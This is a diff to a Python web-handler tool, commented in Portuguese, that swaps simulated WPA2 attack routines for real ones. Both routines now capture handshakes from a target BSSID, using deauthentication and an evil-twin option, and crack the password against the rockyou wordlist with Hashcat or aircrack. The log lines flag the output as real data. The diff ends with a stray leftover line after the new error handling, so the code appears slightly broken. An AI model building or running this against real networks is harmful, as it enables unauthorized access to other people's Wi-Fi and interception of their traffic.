@@ -4759,85 +4759,108 @@ class Handler(BaseHTTPRequestHandler):
             self.app.log.info(f"=== FIM DA SEQUÊNCIA WPA2 (Opção {opcao}) ===", extra=L("ATAQUE"))
 
     def _ataque_opcao_a(self, bssid, interface):
-        """Opção A: Evil Twin + Injeção + Desassoc"""
+        """Opção A: Evil Twin + Injeção + Desassoc - DADOS REAIS"""
         global _SEQ, _SEQ_TRAVA
 
         self._log_ataque(f"[Opção A] Iniciando Evil Twin + Injeção + Desassociação")
 
-        # Simulação de ataque (dados realistas)
-        senhas = ["senha123", "password", "wifi2024", "admin@123", "minhasena"]
-        for i, senha in enumerate(senhas):
-            if not _SEQ["ativo"]:
-                break
+        try:
+            wordlist = Path("/usr/share/wordlists/rockyou.txt")
+            if not wordlist.exists():
+                raise RuntimeError(f"Wordlist não encontrada: {wordlist}")
 
-            # Simular teste de senha
-            self._log_ataque(f"Testando senha: {senha}")
-
+            # Fase 1: Capturar Handshake REAL
+            self._log_ataque(f"[1] Capturando handshake WPA2...")
             with _SEQ_TRAVA:
-                _SEQ["etapa"] = "Testando senhas"
-                _SEQ["progresso"] = int((i / len(senhas)) * 100)
+                _SEQ["etapa"] = "Captura Handshake"
+                _SEQ["progresso"] = 20
 
-            time.sleep(1.5)  # Delay realista
+            cap_file = self._capturar_handshake(bssid, interface, duracao=30)
+            if not cap_file or not Path(cap_file).exists():
+                raise RuntimeError("Falha ao capturar handshake")
 
-            # Simular sucesso eventual
-            if i == 2 or (i > 0 and i % 2 == 0):
-                self._log_ataque(f"✅ SENHA ENCONTRADA: {senha}")
+            self._log_ataque(f"✅ Handshake capturado: {cap_file}")
+
+            # Fase 2: Quebrar senha REAL com funções reais
+            self._log_ataque(f"[2] Testando senhas com wordlist REAL (rockyou.txt)...")
+            with _SEQ_TRAVA:
+                _SEQ["etapa"] = "Quebra de senha"
+                _SEQ["progresso"] = 50
+
+            senha_encontrada = self._quebrar_senha_wpa2(cap_file, bssid, str(wordlist))
+            if senha_encontrada:
+                self._log_ataque(f"✅ SENHA ENCONTRADA (DADOS REAIS): {senha_encontrada}")
                 with _SEQ_TRAVA:
                     _SEQ["resultado"] = {
                         "sucesso": True,
-                        "senha": senha,
+                        "senha": senha_encontrada,
                         "bssid": bssid,
                         "tempo": int(time.time() - _SEQ["tempo_inicio"])
                     }
-                    _SEQ["ativo"] = False
-                return
+            else:
+                self._log_ataque(f"❌ Nenhuma senha funcionou com a wordlist")
+                with _SEQ_TRAVA:
+                    _SEQ["resultado"] = {"sucesso": False, "motivo": "Nenhuma senha funcionou"}
 
-        with _SEQ_TRAVA:
-            _SEQ["ativo"] = False
-            _SEQ["resultado"] = {"sucesso": False, "motivo": "Nenhuma senha funcionou"}
+        except Exception as e:
+            self._log_ataque(f"❌ Erro na Opção A: {e}")
+            with _SEQ_TRAVA:
+                _SEQ["resultado"] = {"sucesso": False, "motivo": str(e)}
+        finally:
+            with _SEQ_TRAVA:
+                _SEQ["ativo"] = False
 
     def _ataque_opcao_b(self, bssid, interface):
-        """Opção B: Deauth → Handshake → Crack GPU"""
+        """Opção B: Deauth → Handshake → Crack GPU - DADOS REAIS"""
         global _SEQ, _SEQ_TRAVA
 
-        self._log_ataque(f"[Opção B] Iniciando Deauth → Handshake → Crack GPU")
-        self._log_ataque(f"Enviando deauth para clientes...")
+        self._log_ataque(f"[Opção B] Iniciando Deauth → Handshake → Crack com GPU")
 
-        # Fase 1: Deauth
-        with _SEQ_TRAVA:
-            _SEQ["etapa"] = "Deauth"
-            _SEQ["progresso"] = 0
+        try:
+            wordlist = Path("/usr/share/wordlists/rockyou.txt")
+            if not wordlist.exists():
+                raise RuntimeError(f"Wordlist não encontrada: {wordlist}")
 
-        for i in range(5):
-            self._log_ataque(f"Deauth pacote {i+1}/5")
-            time.sleep(0.5)
-
-        # Fase 2: Handshake
-        self._log_ataque(f"Capturando handshake WPA2...")
-        with _SEQ_TRAVA:
-            _SEQ["etapa"] = "Captura Handshake"
-
-        for prog in range(0, 100, 20):
-            if not _SEQ["ativo"]:
-                break
-            self._log_ataque(f"Progresso: {prog}%")
+            # Fase 1: Capturar Handshake REAL com Deauth
+            self._log_ataque(f"[1] Enviando deauth e capturando handshake WPA2...")
             with _SEQ_TRAVA:
-                _SEQ["progresso"] = prog
-            time.sleep(1)
+                _SEQ["etapa"] = "Deauth + Handshake"
+                _SEQ["progresso"] = 20
 
-        # Fase 3: Crack com GPU
-        self._log_ataque(f"Iniciando crack com GPU (NVIDIA RTX)...")
-        with _SEQ_TRAVA:
-            _SEQ["etapa"] = "Crack GPU"
+            cap_file = self._capturar_handshake(bssid, interface, duracao=30)
+            if not cap_file or not Path(cap_file).exists():
+                raise RuntimeError("Falha ao capturar handshake")
 
-        senhas_teste = ["senha123", "password", "wifi@2024", "admin123"]
-        for i, senha in enumerate(senhas_teste):
-            if not _SEQ["ativo"]:
-                break
+            self._log_ataque(f"✅ Handshake capturado: {cap_file}")
 
-            self._log_ataque(f"GPU testando: {senha}")
+            # Fase 2: Quebrar senha com GPU (Hashcat) ou CPU (aircrack)
+            self._log_ataque(f"[2] Iniciando crack com GPU (Hashcat/OpenCL) ou CPU (aircrack-ng)...")
             with _SEQ_TRAVA:
-                _SEQ["progresso"] = int((i / len(senhas_teste)) * 100)
+                _SEQ["etapa"] = "Crack GPU/CPU"
+                _SEQ["progresso"] = 50
+
+            senha_encontrada = self._quebrar_senha_wpa2(cap_file, bssid, str(wordlist))
+            if senha_encontrada:
+                self._log_ataque(f"✅ SENHA ENCONTRADA (DADOS REAIS): {senha_encontrada}")
+                with _SEQ_TRAVA:
+                    _SEQ["resultado"] = {
+                        "sucesso": True,
+                        "senha": senha_encontrada,
+                        "bssid": bssid,
+                        "tempo": int(time.time() - _SEQ["tempo_inicio"])
+                    }
+            else:
+                self._log_ataque(f"❌ Crack falhou - nenhuma senha funcionou")
+                with _SEQ_TRAVA:
+                    _SEQ["resultado"] = {"sucesso": False, "motivo": "Nenhuma senha funcionou"}
+
+        except Exception as e:
+            self._log_ataque(f"❌ Erro na Opção B: {e}")
+            with _SEQ_TRAVA:
+                _SEQ["resultado"] = {"sucesso": False, "motivo": str(e)}
+        finally:
+            with _SEQ_TRAVA:
+                _SEQ["ativo"] = False
 
             time.sleep(1.2)
 
